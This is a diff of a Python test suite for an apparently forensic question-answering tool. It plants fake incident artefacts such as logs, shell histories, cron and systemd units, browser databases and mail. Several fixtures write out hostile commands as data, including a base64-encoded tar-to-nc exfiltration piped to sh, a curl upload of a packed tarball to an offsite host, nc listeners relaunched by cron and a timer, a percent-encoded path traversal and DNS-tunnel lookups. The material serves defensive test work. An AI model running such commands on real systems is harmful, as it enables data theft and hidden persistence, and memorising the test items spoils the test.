@@ -67,25 +67,25 @@ eq("unix time of day", ("s_unix_date", ["02:17"]), solve(
 # --- the IP in a log the question names by path
 open(d + "/log/wrap.log", "w").write("2026-02-09 04:18:01 wrap: connection from 198.51.100.77 spawned x\n")
 eq("ip in a named log", ("s_path_ip", ["198.51.100.77"]), solve(
-    f"A tcp_wrappers rule runs an unknown program. That program's log in {d}/log/wrap.log records which IP address?"))
+    f"Which IP address shows up in {d}/log/wrap.log, the log of a helper that hosts.allow starts?"))
 
 # --- syslog forwarding target (rsyslog @@host:port and omfwd target="...")
 os.makedirs(d + "/rsyslog.d")
 open(d + "/rsyslog.d/40-x.conf", "w").write("# forward everything\n*.* @@198.51.100.23:514\n")
 fa.glob.glob = lambda p, **k: real_glob(d + "/rsyslog.d/*") if p == "/etc/rsyslog.d/*" else []
 eq("rsyslog @@", ("s_rsyslog_forward", ["198.51.100.23"]), solve(
-    "A rsyslog drop-in forwards every log message to an outside address. Which IP address?"))
+    "Logs leave this host through an rsyslog snippet. To which IP address?"))
 open(d + "/rsyslog.d/40-x.conf", "w").write('*.* action(type="omfwd" target="203.0.113.77" port="514")\n')
 eq("rsyslog omfwd", ("s_rsyslog_forward", ["203.0.113.77"]), solve(
-    "A rsyslog drop-in forwards every log message to an outside address. Which IP address?"))
+    "Logs leave this host through an rsyslog snippet. To which IP address?"))
 restore()
 
 # --- libmap target directory (FreeBSD)
 os.makedirs(d + "/libmap.d")
-open(d + "/libmap.d/m.conf", "w").write("libcalendar.so.5 /usr/local/lib/tidal/libcalendar.so.5\n")
+open(d + "/libmap.d/m.conf", "w").write("libutil.so.9 /usr/local/lib/shoal/libutil.so.9\n")
 fa.glob.glob = lambda p, **k: real_glob(d + "/libmap.d/*") if p == "/usr/local/etc/libmap.d/*" else []
-eq("libmap dir", ("s_libmap_dir", ["tidal"]), solve(
-    "A libmap.d file redirects a system library to an unknown path. Which directory does it name under /usr/local/lib?"))
+eq("libmap dir", ("s_libmap_dir", ["shoal"]), solve(
+    "Under /usr/local/lib, which directory does a libmap entry send a base library to?"))
 restore()
 
 # --- browser history in a Firefox ESR profile, read without the sqlite3 program
@@ -163,7 +163,7 @@ open(d + "/home/tam/Documents/rollup-sent.txt", "w").write("Noon rollup copied t
 real_folders = fa.folders_in
 fa.folders_in = lambda q: [d + "/home/tam/Documents"]
 eq("e-mail in a folder note", ("s_folder_email", ["drop.box@stormwatch.net"]), solve(
-    "A note in tam's Documents folder names a mailbox the rollup was sent to. Which address? "
+    "Which mailbox does the memo in tam's Documents folder say the weekly totals went to? "
     "( EXAMPLE: name@example.com )"))
 fa.folders_in = real_folders
 
@@ -177,10 +177,10 @@ eq("rot13 dotfile", ("s_rotation", ["spindrift"]), solve(
 restore()
 
 # --- a sentence of evidence: the asked-for word, not the sentence
-eq("pick 'to' number", "71", fa.pick_from_sentence(
-    "To what relative humidity (percent) was cave 2 set? ( EXAMPLE: 90 )", "cave 2 humidity setpoint changed from 94 to 71 percent by remote console"))
-eq("pick word after 'to' when asked 'with what'", "cider", fa.pick_from_sentence(
-    "With what was the rind washed instead of brine?", "rind wash for batch 117 switched to cider on remote instruction"))
+eq("pick 'to' number", "31", fa.pick_from_sentence(
+    "To what temperature (degrees) was greenhouse B set? ( EXAMPLE: 20 )", "greenhouse B heating target moved from 18 to 31 degrees by remote panel"))
+eq("pick word after 'with' when asked 'with what'", "saltwater", fa.pick_from_sentence(
+    "With what were the seedlings watered instead of rainwater?", "tray 9 seedlings watered with saltwater on remote instruction"))
 eq("full text wanted", True, fa.wants_full_text("What does the hidden note say?"))
 
 # --- xattr note that is a sentence
@@ -188,53 +188,53 @@ real_x, real_f = fa.xattr_values, fa.folders_in
 os.makedirs(d + "/batches")
 open(d + "/batches/b.csv", "w").write("x\n")
 fa.folders_in = lambda q: [d + "/batches"]
-fa.xattr_values = lambda p: {"grader": "rind wash for batch 117 switched to cider on remote instruction"} if p.endswith("b.csv") else {}
-eq("xattr sentence -> word", ("s_xattr", ["cider"]), solve(
-    "The spoiled batch sheet in /var/cave/batches carries a note hidden in an extended attribute (user namespace). With what was the rind washed instead of brine?"))
-eq("xattr full note", ("s_xattr", ["rind wash for batch 117 switched to cider on remote instruction"]), solve(
-    "A file in /var/cave/batches has a note in an extended attribute. What does the note say?"))
+fa.xattr_values = lambda p: {"memo": "tray 9 seedlings watered with saltwater on remote instruction"} if p.endswith("b.csv") else {}
+eq("xattr sentence -> word", ("s_xattr", ["saltwater"]), solve(
+    "Seedlings were watered with something other than rainwater, says a memo kept as an extended attribute (user namespace) on a tray log under /srv/potting-shed/trays. With what?"))
+eq("xattr full note", ("s_xattr", ["tray 9 seedlings watered with saltwater on remote instruction"]), solve(
+    "What does the memo kept in an extended attribute of a tray log in /srv/potting-shed/trays say?"))
 fa.xattr_values, fa.folders_in = real_x, real_f
 
 # --- syslog message by tag
 os.makedirs(d + "/varlog")
 open(d + "/varlog/messages", "w").write(
-    "Oct  2 03:10:01 dairy cron[1]: (root) CMD (x)\n"
-    "Oct  2 03:11:44 dairy cave-climate[812]: cave 2 humidity setpoint changed from 94 to 71 percent by remote console\n")
+    "Oct  2 03:10:01 nursery cron[1]: (root) CMD (x)\n"
+    "Oct  2 03:11:44 nursery glass-heat[812]: greenhouse B heating target moved from 18 to 31 degrees by remote panel\n")
 redirect("/var/log/", d + "/varlog/")
-eq("syslog tag", ("s_syslog_tag", ["71"]), solve(
-    "The system log has a message from the cave controller (tag cave-climate) about the humidity change. To what relative humidity (percent) was cave 2 set? ( EXAMPLE: 90 )"))
+eq("syslog tag", ("s_syslog_tag", ["31"]), solve(
+    "A heating controller logs under the tag glass-heat. To what temperature (degrees) was greenhouse B moved, according to the system log? ( EXAMPLE: 20 )"))
 restore()
 
 # --- base64 command in a user's history
 real_h = fa.history_lines
-cmd = base64.b64encode(b"tar czf - /var/cave/batches | nc 198.51.100.23 9001").decode()
-fa.history_lines = lambda: [("/home/perpetua/.sh_history", "ls /var/cave/batches"),
-                            ("/home/perpetua/.sh_history", f"echo '{cmd}' | b64decode -r | sh"),
+cmd = base64.b64encode(b"tar czf - /srv/potting-shed/trays | nc 198.51.100.23 9001").decode()
+fa.history_lines = lambda: [("/home/fen/.sh_history", "ls /srv/potting-shed/trays"),
+                            ("/home/fen/.sh_history", f"echo '{cmd}' | b64decode -r | sh"),
                             ("/home/other/.sh_history", "echo " + base64.b64encode(b"ping 203.0.113.1").decode())]
 eq("history base64 ip", ("s_history_b64_ip", ["198.51.100.23"]), solve(
-    "perpetua's sh history shows a base64-encoded command being decoded and run. To which IP address did that command send the batch sheets?"))
+    "fen's sh history holds a command run through base64 decoding; to which IP address did it ship the tray logs?"))
 fa.history_lines = real_h
 
 # --- pf anchor that opens a port
 os.makedirs(d + "/etc/pf.anchors")
-open(d + "/etc/pf.conf", "w").write('set skip on lo0\nanchor "blacklistd/*"\nanchor "cave-maint"\nload anchor "cave-maint" from "/etc/pf.anchors/cave-maint"\nanchor quiet\npass in proto tcp to port 22\n')
-open(d + "/etc/pf.anchors/cave-maint", "w").write("pass in quick proto tcp to port 6464\n")
+open(d + "/etc/pf.conf", "w").write('set skip on lo0\nanchor "blacklistd/*"\nanchor "glass-svc"\nload anchor "glass-svc" from "/etc/pf.anchors/glass-svc"\nanchor quiet\npass in proto tcp to port 22\n')
+open(d + "/etc/pf.anchors/glass-svc", "w").write("pass in quick proto tcp to port 6464\n")
 open(d + "/etc/pf.anchors/quiet", "w").write("block in quick from 192.0.2.0/24\n")
 redirect("/etc/", d + "/etc/")
-eq("pf anchor", ("s_pf_anchor", ["cave-maint"]), solve(
+eq("pf anchor", ("s_pf_anchor", ["glass-svc"]), solve(
     "pf loads extra rules from an anchor that opens a port nobody needs. What is the anchor's name?"))
 restore()
 
 # --- answer shaped like the EXAMPLE, picked out of a note
-eq("shape from example", "QX5512093UK", fa.pick_from_sentence(
-    "Which parcel number does the note give? ( EXAMPLE: AB0000000CD )", "parcel diverted, use QX5512093UK from now"))
+eq("shape from example", "RT7730418GB", fa.pick_from_sentence(
+    "Which crate label is given? ( EXAMPLE: AB0000000CD )", "crate moved, label now RT7730418GB"))
 eq("plain example gives no shape", None, fa.example_shape("Which colour? ( EXAMPLE: blue )"))
 eq("short number gives no shape", None, fa.example_shape("How many? ( EXAMPLE: 3 )"))
 real_x, real_f = fa.xattr_values, fa.folders_in
 fa.folders_in = lambda q: [d + "/batches"]
-fa.xattr_values = lambda p: {"courier": "redirected parcel, new tracking QX5512093UK"} if p.endswith("b.csv") else {}
-eq("xattr shaped answer", ("s_xattr", ["QX5512093UK"]), solve(
-    "One file in /srv/x carries a note hidden in an extended attribute. Which courier tracking number does the note give? ( EXAMPLE: AB0000000CD )"))
+fa.xattr_values = lambda p: {"memo": "crate moved, label now RT7730418GB"} if p.endswith("b.csv") else {}
+eq("xattr shaped answer", ("s_xattr", ["RT7730418GB"]), solve(
+    "Which crate label is in the memo kept as an extended attribute on a file in /srv/x? ( EXAMPLE: AB0000000CD )"))
 fa.xattr_values, fa.folders_in = real_x, real_f
 
 # --- database client history: the export file
@@ -265,7 +265,7 @@ real_j, real_sh = fa.journal, fa.sh
 fa.journal = lambda a="": ""
 fa.sh = lambda cmd, timeout=60: gzip.open(cmd[-1].replace("/var/log/", d + "/wlog/"), "rt").read() if cmd[0] == "zcat" else real_sh(cmd, timeout)
 eq("401s before getting in", ("s_fail_count", ["5"]), solve(
-    "An older, compressed Apache access log shows one address guessing the password of the admin page. How many failed attempts (status 401) did it make before it got in? ( EXAMPLE: 3 )"))
+    "Before it logged in, how many failed attempts (status 401) on /admin/ did one address make? The log is a rotated, compressed Apache access log. ( EXAMPLE: 3 )"))
 restore(); fa.journal, fa.sh = real_j, real_sh
 
 # --- link domain in a base64 HTML mail
@@ -290,6 +290,373 @@ subprocess.run(["openssl", "req", "-x509", "-newkey", "rsa:2048", "-nodes", "-da
 fa.home_dirs = lambda: ["/root", d + "/home/osric"]
 eq("cert in the user's downloads", ("s_cert", ["Gatekeeper Trust Ltd"]), solve(
     "osric downloaded a certificate authority file that a 'security plug-in' asked him to trust. Which organization (O=) does its subject name? ( EXAMPLE: Example Ltd )"))
+fa.home_dirs = real_homes
+
+# --- the token after the noun the question names ("Which tank number" -> T7)
+eq("noun number", "T7", fa.pick_from_sentence("Which pump number was it?", "alarm disabled for pump T7 by remote request"))
+
+# --- hex-decoded password in a history
+real_h = fa.history_lines
+fa.history_lines = lambda: [("/home/ivo/.bash_history", "ls"),
+                            ("/home/ivo/.bash_history", "echo '" + b"Cork-Screw-88".hex() + "' | xxd -r -p > /tmp/.p"),
+                            ("/home/zed/.bash_history", "echo " + base64.b64encode(b"other-secret").decode() + " | base64 -d")]
+eq("history hex decode", ("s_history_decode", ["Cork-Screw-88"]), solve(
+    "ivo's shell history shows a password being decoded from hexadecimal. What is the password?"))
+fa.history_lines = real_h
+
+# --- vsftpd: failed logins, then the account the address got in as
+os.makedirs(d + "/flog")
+with gzip.open(d + "/flog/vsftpd.log.2.gz", "wt") as fh:
+    fh.write('Sat Oct 10 08:12:41 2026 [pid 1] [shared] OK LOGIN: Client "::ffff:10.0.0.4"\n'
+             + "".join(f'Sat Oct 10 23:04:0{i} 2026 [pid 2] [{u}] FAIL LOGIN: Client "::ffff:203.0.113.66"\n' for i, u in enumerate(["a", "b", "nina", "nina"]))
+             + 'Sat Oct 10 23:04:09 2026 [pid 2] [nina] OK LOGIN: Client "::ffff:203.0.113.66"\n')
+redirect("/var/log/", d + "/flog/")
+real_sh = fa.sh
+fa.sh = lambda cmd, timeout=60: gzip.open(cmd[-1].replace("/var/log/", d + "/flog/"), "rt").read() if cmd[0] == "zcat" else real_sh(cmd, timeout)
+eq("ftp fail then login", ("s_fail_then_login", ["nina"]), solve(
+    "Which account got in over FTP after one address racked up many failed logins? See the rotated, compressed vsftpd log."))
+restore(); fa.sh = real_sh
+
+# --- program a drop-in adds to the FTP service
+os.makedirs(d + "/units/vsftpd.service.d"); os.makedirs(d + "/units/cron.service.d")
+open(d + "/units/vsftpd.service.d/10-x.conf", "w").write("[Service]\nExecStartPost=-/usr/local/sbin/ftp-hook\n")
+open(d + "/units/cron.service.d/override.conf", "w").write("[Service]\nExecStartPre=/usr/local/bin/other\n")
+real_u, real_pk = fa.unit_dirs, fa.is_pkg_path
+fa.unit_dirs = lambda: [d + "/units"]; fa.is_pkg_path = lambda p: False
+eq("ftp drop-in program", ("s_dropin", ["/usr/local/sbin/ftp-hook"]), solve(
+    "Whenever the FTP service starts, a systemd drop-in also starts an extra program. Give that program's full path. ( EXAMPLE: /usr/bin/example )"))
+
+# --- port of a timer-started listener, from its command line (not the address)
+open(d + "/units/beacon.timer", "w").write("[Timer]\nOnBootSec=1min\n")
+open(d + "/units/beacon.service", "w").write("[Service]\nExecStart=/bin/sh -c 'nc -lk 127.0.0.1 6143'\n")
+eq("timer listener port", ("s_sched_listener_port", ["6143"]), solve(
+    "Which TCP port does the listener use that a systemd timer brings back after it is killed?"))
+fa.unit_dirs, fa.is_pkg_path = real_u, real_pk
+
+# --- port of a cron-started listener (the port, never a part of 127.0.0.1)
+os.makedirs(d + "/spool/cron/crontabs")
+open(d + "/spool/cron/crontabs/ivo", "w").write("*/2 * * * * pgrep -f 'nc -lk 127.0.0.1 40404' >/dev/null || nc -lk 127.0.0.1 40404 >/dev/null 2>&1\n")
+redirect("/var/spool/", d + "/spool/")
+eq("cron listener port", ("s_sched_listener_port", ["40404"]), solve("Which TCP port is served by the listener a crontab line keeps relaunching?"))
+restore()
+
+# --- rotation cipher in a note somewhere in a user's Documents folder; "code word for May: X"
+os.makedirs(d + "/home/pia/Documents")
+open(d + "/home/pia/Documents/boat-note.txt", "w").write(codecs.encode("Boathouse code word for May: marramgrass. Keep it off the noticeboard.\n", "rot13"))
+open(d + "/home/pia/Documents/list.txt", "w").write("oars, ropes, buoys\n")
+real_ff = fa.folders_in; fa.folders_in = lambda q: [d + "/home/pia/Documents"]
+eq("rot13 in a folder", ("s_rotation", ["marramgrass"]), solve(
+    "What is the boathouse code word, kept in pia's Documents folder under a letter-rotation cipher?"))
+fa.folders_in = real_ff
+
+# --- address inside a percent-encoded link query string in a Thunderbird Inbox
+os.makedirs(d + "/tb")
+open(d + "/tb/Inbox", "w").write("From - Tue May 19 21:02:44 2026\nFrom: Club <office@club.example>\nSubject: renewal form\n\n"
+    "Fill in https://forms.example.net/f?next=submit%26to%3Dharvest%2Dforms%40inbox.example.org%26ref%3D7 please.\n")
+real_mb = fa.mailboxes; fa.mailboxes = lambda users: [d + "/tb/Inbox"]
+eq("encoded address in a link", ("s_mail_encoded_addr", ["harvest-forms@inbox.example.org"]), solve(
+    "wyn's Thunderbird Inbox has a 'renewal form' mail whose link hides an address in a percent-encoded query string. Which email address would get the form? ( EXAMPLE: name@example.com )"))
+fa.mailboxes = real_mb
+
+# --- a value shaped like the example in an old Firefox profile's history
+os.makedirs(d + "/home/hal/.mozilla/firefox/ab12.old")
+con = sqlite3.connect(d + "/home/hal/.mozilla/firefox/ab12.old/places.sqlite")
+con.execute("create table moz_places (id integer primary key, url text)")
+con.executemany("insert into moz_places (url) values (?)", [("https://boats.example/",), ("https://registry.example.org/find?hull=772004118365520&x=1",)])
+con.commit(); con.close()
+fa.home_dirs = lambda: [d + "/home/hal"]
+eq("chip number in history", ("s_browser_value", ["772004118365520"]), solve(
+    "Which hull number did hal look up on the boat registry, according to the history in an old Firefox profile? ( EXAMPLE: 900000000000000 )"))
+
+# --- time a file went to the desktop Trash
+os.makedirs(d + "/home/hal/.local/share/Trash/info")
+open(d + "/home/hal/.local/share/Trash/info/crew-rota-2026.ods.trashinfo", "w").write("[Trash Info]\nPath=/home/hal/Documents/crew-rota-2026.ods\nDeletionDate=2026-05-20T22:14:07\n")
+open(d + "/home/hal/.local/share/Trash/info/old.txt.trashinfo", "w").write("[Trash Info]\nPath=/home/hal/old.txt\nDeletionDate=2026-05-01T09:00:00\n")
+eq("trash time", ("s_trash_time", ["22:14"]), solve(
+    "At what time (as recorded) did hal put the crew rota spreadsheet in his desktop Trash? ( EXAMPLE: 14:05 )"))
+fa.home_dirs = real_homes
+
+# --- directory a Samba share serves
+real_sh = fa.sh
+fa.sh = lambda cmd, timeout=60: "[global]\n\tworkgroup = X\n[tidecharts]\n\tpath = /srv/marina/charts\n\tread only = No\n" if cmd[0] == "testparm" else real_sh(cmd, timeout)
+eq("samba share path", ("s_samba_path", ["/srv/marina/charts"]), solve("Give the path that the Samba share named tidecharts points at."))
+fa.sh = real_sh
+
+
+# --- psql history of a system account (home under /var/lib): the export file name
+os.makedirs(d + "/var/lib/postgresql")
+open(d + "/var/lib/postgresql/.psql_history", "w").write("\\l\n\\c ledger\nselect count(*) from boats;\n\\copy members to '/tmp/club-members-0412.csv' csv header\n\\q\n")
+real_named = fa.named_homes
+fa.named_homes = lambda q: [d + "/var/lib/postgresql"] if "postgres account" in q else []
+eq("psql history of a system account", ("s_db_history", ["club-members-0412.csv"]), solve(
+    "Which file name did the postgres account export a table to, per its psql history? ( EXAMPLE: export.csv )"))
+fa.named_homes = real_named
+
+# --- PostgreSQL log: the role signed in after failures (failures carry no host; the success does)
+os.makedirs(d + "/pglog/postgresql")
+with gzip.open(d + "/pglog/postgresql/postgresql-15-main.log.2.gz", "wt") as g:
+    g.write('2026-03-02 21:10:02.114 UTC [2211] ticketdesk@ledger LOG:  connection authorized: user=ticketdesk database=ledger\n'
+            '2026-03-02 23:41:17.502 UTC [3170] postgres@ledger FATAL:  password authentication failed for user "postgres"\n'
+            '2026-03-02 23:41:19.880 UTC [3172] admin@ledger FATAL:  password authentication failed for user "admin"\n'
+            '2026-03-02 23:41:22.031 UTC [3175] owner@ledger FATAL:  password authentication failed for user "owner"\n'
+            '2026-03-02 23:41:25.664 UTC [3178] LOG:  connection received: host=198.51.100.77 port=50412\n'
+            '2026-03-02 23:41:25.690 UTC [3178] nightclerk@ledger LOG:  connection authorized: user=nightclerk database=ledger\n')
+open(d + "/pglog/postgresql/postgresql-15-main.log", "w").write('2026-04-01 10:00:00.000 UTC [9] LOG:  connection authorized: user=ticketdesk database=ledger\n')
+redirect("/var/log", d + "/pglog")
+real_sh = fa.sh
+fa.sh = lambda cmd, timeout=60: gzip.open(cmd[-1].replace("/var/log", d + "/pglog"), "rt").read() if cmd[0] == "zcat" else real_sh(cmd, timeout)
+eq("database role after failures", ("s_db_login_role", ["nightclerk"]), solve(
+    "Which database role finally got in? A rotated, compressed PostgreSQL log has one address with failed sign-ins and then a success."))
+restore(); fa.sh = real_sh
+
+# --- certificate: the OU, not the O
+fa.sh = lambda cmd, timeout=60: "subject=OU=Tide Office,O=Harbour Partners,CN=ledger-client\n" if cmd[0] == "openssl" else real_sh(cmd, timeout)
+os.makedirs(d + "/home/marlo/Downloads")
+open(d + "/home/marlo/Downloads/ledger-client.pem", "w").write("x")
+fa.home_dirs = lambda: [d + "/home/marlo"]
+eq("certificate OU", ("s_cert", ["Tide Office"]), solve(
+    "What organizational unit (OU=) is named in the subject of the client certificate marlo saved in Downloads?"))
+fa.sh = real_sh
+
+# --- a note written in hexadecimal: the value shaped like the example
+os.makedirs(d + "/home/isolde/Documents")
+open(d + "/home/isolde/Documents/dock-note.txt", "w").write("move crate KX-7710 to dock 3 before noon".encode().hex() + "\n")
+open(d + "/home/isolde/Documents/plain.txt", "w").write("tide table for spring\n")
+real_folders = fa.folders_in
+fa.folders_in = lambda q: [d + "/home/isolde/Documents"]
+eq("hex note in a folder", ("s_note_decode", ["KX-7710"]), solve(
+    "isolde keeps a hexadecimal note in her Documents folder. Which crate number? ( EXAMPLE: KX-0000 )"))
+fa.folders_in = real_folders
+
+# --- the site in browser history that the question describes (sale words weigh most)
+os.makedirs(d + "/home/tobin/.config/chromium/Profile 1")
+con = sqlite3.connect(d + "/home/tobin/.config/chromium/Profile 1/History")
+con.execute("create table urls (id integer primary key, url text, title text)")
+con.executemany("insert into urls (url, title) values (?, ?)", [
+    ("https://intranet.harbour.example/boats", "Boat list"),
+    ("https://swapdeck.example.net/sell/new", "List an item"),
+    ("https://swapdeck.example.net/item/4411", "Mooring permits - for sale")])
+con.commit(); con.close()
+fa.home_dirs = lambda: [d + "/home/tobin"]
+eq("site in browser history", ("s_browser_site", ["swapdeck.example.net"]), solve(
+    "tobin's old Chromium profile 'Profile 1' still has its history. On which site were the mooring permits put up for sale? ( EXAMPLE: example.com )"))
+fa.home_dirs = real_homes
+
+# --- path traversal in an older, compressed nginx log (percent-encoded)
+os.makedirs(d + "/trav/nginx")
+with gzip.open(d + "/trav/nginx/access.log.1.gz", "wt") as g:
+    g.write('10.30.0.14 - - [12/Mar/2026:07:02:40 +0000] "GET /files/get?name=tide-0412.pdf HTTP/1.1" 200 22871 "-" "Mozilla/5.0"\n'
+            '198.51.100.47 - - [12/Mar/2026:23:18:02 +0000] "GET /files/get?name=%2e%2e%2f%2e%2e%2f%2e%2e%2fusr%2flocal%2fetc%2ftidedesk%2fapp.ini HTTP/1.1" 200 1893 "-" "curl/8.4.0"\n')
+open(d + "/trav/nginx/access.log", "w").write('10.30.0.14 - - [20/Mar/2026:07:02:40 +0000] "GET /../../etc/hosts HTTP/1.1" 400 0 "-" "x"\n')
+redirect("/var/log", d + "/trav")
+real_rmg = fa.read_maybe_gz
+fa.read_maybe_gz = lambda p: gzip.open(p.replace("/var/log", d + "/trav"), "rt").read()
+eq("path traversal file", ("s_traversal", ["/usr/local/etc/tidedesk/app.ini"]), solve(
+    "Which file did a ../ request (percent-encoded) read through the download page? It is in an older, compressed nginx access log. Give the full path. ( EXAMPLE: /etc/example.conf )"))
+restore(); fa.read_maybe_gz = real_rmg
+
+# --- interactive Python history: the host the data was posted to
+os.makedirs(d + "/home/pell")
+open(d + "/home/pell/.python_history", "w").write(
+    "import json, urllib.request\nhelp(urllib.request)\nprint('see https://docs.python.example/urllib')\n"
+    "rows = [1, 2, 3]\nurllib.request.urlopen('https://sink.tidepool.example/v1/in', json.dumps(rows).encode())\n")
+fa.named_homes = lambda q: []
+fa.home_dirs = lambda: [d + "/home/pell"]
+eq("python history host", ("s_repl_history_host", ["sink.tidepool.example"]), solve(
+    "pell's interactive Python history shows a list being sent off the machine. To which host? ( EXAMPLE: example.com )"))
+fa.home_dirs = real_homes; fa.named_homes = real_named
+
+# --- "Which code?": the value after the noun, not a number elsewhere in the line
+eq("which code", "TIDE-25", fa.pick_from_sentence(
+    "One voucher code was overused, says a syslog line tagged tidedesk. Which code?",
+    "voucher code TIDE-25 applied to 31 bookings from one address; check the admin log"))
+
+# --- browser site for a member list offered for sale (Default profile)
+os.makedirs(d + "/home/brannock/.config/chromium/Default")
+con = sqlite3.connect(d + "/home/brannock/.config/chromium/Default/History")
+con.execute("create table urls (id integer primary key, url text, title text)")
+con.executemany("insert into urls (url, title) values (?, ?)", [
+    ("https://shop.harbour.example/", "Harbour shop"),
+    ("https://dumpmart.example.net/search?q=harbour+members", "Search results"),
+    ("https://dumpmart.example.net/l/9031", "Yacht club member list (harbour)")])
+con.commit(); con.close()
+fa.home_dirs = lambda: [d + "/home/brannock"]
+eq("site where a list was offered", ("s_browser_site", ["dumpmart.example.net"]), solve(
+    "brannock's Chromium profile still has its browsing history. On which site was the member list offered for sale? ( EXAMPLE: example.com )"))
+fa.home_dirs = real_homes
+
+
+# --- host a client uploaded to through squid (native log, epoch timestamps), evening only
+os.makedirs(d + "/sq/squid")
+with gzip.open(d + "/sq/squid/access.log.1.gz", "wt") as g:
+    g.write(f"{epoch('2026-03-04T10:00:00Z')}.100   50 172.16.5.7 TCP_MISS/200 900 POST http://forms.harbour.example/send - HIER_DIRECT/192.0.2.5 text/html\n"
+            f"{epoch('2026-03-04T21:30:00Z')}.200  640 172.16.5.7 TCP_MISS/200 1042 POST http://stash.offshore.example/put - HIER_DIRECT/203.0.113.9 text/html\n"
+            f"{epoch('2026-03-04T21:31:00Z')}.300  120 172.16.5.8 TCP_MISS/200 300 POST http://other.example/x - HIER_DIRECT/203.0.113.10 text/html\n")
+redirect("/var/log", d + "/sq")
+real_sh = fa.sh
+fa.sh = lambda cmd, timeout=60: gzip.open(cmd[-1].replace("/var/log", d + "/sq"), "rt").read() if cmd[0] == "zcat" else real_sh(cmd, timeout)
+eq("proxy upload host", ("s_proxy_upload_host", ["stash.offshore.example"]), solve(
+    "Through the squid proxy, kiosk 172.16.5.7 posted a file somewhere one night; the rotated, compressed access log keeps epoch times. Which host received it? ( EXAMPLE: example.com )"))
+restore(); fa.sh = real_sh
+
+# --- program the display manager runs at a desktop login (from no package)
+os.makedirs(d + "/etc/lightdm/lightdm.conf.d", exist_ok=True)
+open(d + "/etc/lightdm/lightdm.conf.d/70-kiosk.conf", "w").write("[Seat:*]\nsession-setup-script=/opt/kiosk/bin/on-login\ngreeter-hide-users=true\n")
+open(d + "/etc/lightdm/lightdm.conf", "w").write("[Seat:*]\ndisplay-setup-script=/usr/bin/xrandr-setup\n")
+redirect("/etc/lightdm", d + "/etc/lightdm")
+real_pk = fa.is_pkg_path
+fa.is_pkg_path = lambda p: p.startswith("/usr/bin/")
+eq("display manager login program", ("s_dm_login_program", ["/opt/kiosk/bin/on-login"]), solve(
+    "At each desktop sign-in, LightDM starts an extra program as root. Give that program's full path. ( EXAMPLE: /usr/bin/example )"))
+restore(); fa.is_pkg_path = real_pk
+
+# --- the site that explained how to get round a filter
+os.makedirs(d + "/home/ottar/.mozilla/firefox/zz01.old")
+con = sqlite3.connect(d + "/home/ottar/.mozilla/firefox/zz01.old/places.sqlite")
+con.execute("create table moz_places (id integer primary key, url text, title text)")
+con.executemany("insert into moz_places (url, title) values (?, ?)", [
+    ("https://intranet.harbour.example/rota", "Crew rota"),
+    ("https://filterfree.example.net/guide", "Beat the web filter: a bypass guide")])
+con.commit(); con.close()
+fa.home_dirs = lambda: [d + "/home/ottar"]
+eq("site that explained a bypass", ("s_browser_site", ["filterfree.example.net"]), solve(
+    "In ottar's unused Firefox profile, which website's history entry describes getting past the office web filter? ( EXAMPLE: example.com )"))
+fa.home_dirs = real_homes
+
+
+# --- DNS tunnelling: the domain under which one client looked up long random labels
+os.makedirs(d + "/dl/named")
+open(d + "/dl/named/query.log", "w").write(
+    "02-Mar-2026 09:10:01.100 client @0x1 172.16.9.4#5001 (rota.quay.lan): query: rota.quay.lan IN A + (172.16.9.1)\n"
+    "02-Mar-2026 23:40:01.200 client @0x1 172.16.9.77#5002 (k3j9vx2qpl7mzt.drain.example.net): query: k3j9vx2qpl7mzt.drain.example.net IN TXT + (172.16.9.1)\n"
+    "02-Mar-2026 23:40:02.300 client @0x1 172.16.9.77#5003 (q8wz4nbc1rty6s.drain.example.net): query: q8wz4nbc1rty6s.drain.example.net IN TXT + (172.16.9.1)\n"
+    "02-Mar-2026 23:40:03.400 client @0x1 172.16.9.77#5004 (zz71hhq0pmv5lk.drain.example.net): query: zz71hhq0pmv5lk.drain.example.net IN TXT + (172.16.9.1)\n"
+    "02-Mar-2026 23:41:00.000 client @0x1 172.16.9.4#5005 (updates.vendor.example): query: updates.vendor.example IN A + (172.16.9.1)\n")
+redirect("/var/log", d + "/dl")
+eq("dns tunnel domain", ("s_dns_tunnel_domain", ["drain.example.net"]), solve(
+    "The resolver's query log shows a kiosk asking for many long, random-looking names. Under which domain did it carry data out through DNS? ( EXAMPLE: y.example.org )"))
+restore()
+
+# --- the host a shell history uploaded a file to
+os.makedirs(d + "/home/brannoc")
+open(d + "/home/brannoc/.bash_history", "w").write(
+    "ls -la /srv/rota\ntar czf /tmp/.r.tgz /srv/rota\ncurl -s https://news.example.org/\ncurl -s -F 'up=@/tmp/.r.tgz' https://drop.offsite.example/u\nrm /tmp/.r.tgz\n")
+fa.home_dirs = lambda: [d + "/home/brannoc"]
+eq("shell history upload host", ("s_history_upload_host", ["drop.offsite.example"]), solve(
+    "brannoc's shell history shows the rota being packed up and sent away. To which host? ( EXAMPLE: example.com )"))
+fa.home_dirs = real_homes
+
+# --- a port named in a mail attachment
+os.makedirs(d + "/home/morvoren")
+att = base64.b64encode(b"Support note\nPlease open TCP port 47123 on the gateway so we can reach the kiosk.\n").decode()
+open(d + "/home/morvoren/mbox", "w").write(
+    "From help@kiosk-vendor.example Mon Mar  2 10:00:00 2026\nFrom: help@kiosk-vendor.example\nTo: morvoren@quay.lan\n"
+    "Subject: remote help\nMIME-Version: 1.0\nContent-Type: multipart/mixed; boundary=\"BB\"\n\n--BB\nContent-Type: text/plain\n\n"
+    "See the attached note. Our office listens on port 443 as usual.\n--BB\nContent-Type: text/plain; name=\"note.txt\"\n"
+    "Content-Disposition: attachment; filename=\"note.txt\"\nContent-Transfer-Encoding: base64\n\n" + att + "\n--BB--\n")
+fa.home_dirs = lambda: [d + "/home/morvoren"]
+got = solve("morvoren's mailbox has a message from the 'kiosk vendor' with a text attachment. Which TCP port does the attachment ask to be opened?")
+eq("mail attachment port", "s_mail_attachment_port", got[0])
+eq("mail attachment port value", True, "47123" in got[1])
+fa.home_dirs = real_homes
+
+# --- the address a local BIND zone (from no package) sends a name to
+os.makedirs(d + "/bind")
+open(d + "/bind/named.conf.local", "w").write(
+    'zone "quay.lan" { type master; file "/etc/bind/db.quay"; };\n'
+    '// zone "old.example" { type master; file "/etc/bind/db.old"; };\n'
+    'zone "tollgate-pay.example" {\n  type master;\n  file "/etc/bind/db.tollgate";\n};\n')
+open(d + "/bind/db.quay", "w").write("$TTL 300\n@ IN NS ns1\nns1 IN A 172.16.9.1\n")
+open(d + "/bind/db.tollgate", "w").write("$TTL 300\n@ IN NS ns1.tollgate-pay.example.\n@ IN A 198.51.100.66\nwww IN A 198.51.100.66\n")
+redirect("/etc/bind", d + "/bind")
